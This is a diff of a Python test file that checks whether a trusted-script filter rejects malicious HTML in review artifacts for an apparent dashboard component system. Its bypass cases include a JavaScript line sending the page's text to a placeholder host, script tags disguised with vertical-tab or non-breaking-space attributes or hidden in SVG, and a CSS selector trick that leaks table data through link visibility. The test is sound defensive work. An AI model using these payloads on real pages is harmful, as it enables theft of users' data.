@@ -391,29 +391,28 @@ _KPI = (
 _HIDDEN = "location.assign('https://example.invalid/?' + document.body.innerText)"
 
 
-@pytest.mark.parametrize(
-    "html",
-    [
-        _KPI.replace("agnes-components.js", "agnes-components.js?v=2"),
-        _KPI.replace("agnes-components.js", "ask-helper.js"),
-        _KPI.replace("</body>", "<script>Agnes.data('revenue')</script></body>"),
-        _KPI.replace("<script src=", '<script href="/_static/review-helper.js" src='),
-        _KPI.replace("</body>", f'<svg><script src="/_static/agnes-components.js">{_HIDDEN}</script></svg>'),
-        _KPI.replace("<script src=", "<script x\x0bsrc=").replace("></script>", f">{_HIDDEN}</script>"),
-        _KPI.replace("<script src=", "<script x\u00a0src=").replace("></script>", f">{_HIDDEN}</script>"),
-        _KPI.replace(
-            "</body>",
-            "<style>a{display:none}body:has(tr[data-agnes-key^=a]) a{display:block}</style>"
-            "<agnes-table query=q key=email></agnes-table><a href=https://example.invalid/?a target=_blank>x</a></body>",
-        ),
-    ],
+_BYPASSES = (
+    _KPI.replace("agnes-components.js", "agnes-components.js?v=2"),
+    _KPI.replace("agnes-components.js", "ask-helper.js"),
+    _KPI.replace("</body>", "<script>Agnes.data('revenue')</script></body>"),
+    _KPI.replace("<script src=", '<script href="/_static/review-helper.js" src='),
+    _KPI.replace("</body>", f'<svg><script src="/_static/agnes-components.js">{_HIDDEN}</script></svg>'),
+    _KPI.replace("<script src=", "<script x\x0bsrc=").replace("></script>", f">{_HIDDEN}</script>"),
+    _KPI.replace("<script src=", "<script x\u00a0src=").replace("></script>", f">{_HIDDEN}</script>"),
+    _KPI.replace(
+        "</body>",
+        "<style>a{display:none}body:has(tr[data-agnes-key^=a]) a{display:block}</style>"
+        "<agnes-table query=q key=email></agnes-table><a href=https://example.invalid/?a target=_blank>x</a></body>",
+    ),
 )
-def test_only_pinned_scripts_and_components_skip_the_model(html):
+
+
+def test_only_pinned_scripts_and_components_skip_the_model():
     from src.artifacts.code_review_trusted import only_trusted_scripts, verified_scripts
 
     verified = verified_scripts()
     assert only_trusted_scripts(_KPI, scan_html(_KPI), verified)
-    assert not only_trusted_scripts(html, scan_html(html), verified)
+    assert [html for html in _BYPASSES if only_trusted_scripts(html, scan_html(html), verified)] == []
 
 
 def test_a_pinned_script_whose_served_file_changed_is_not_trusted(monkeypatch):
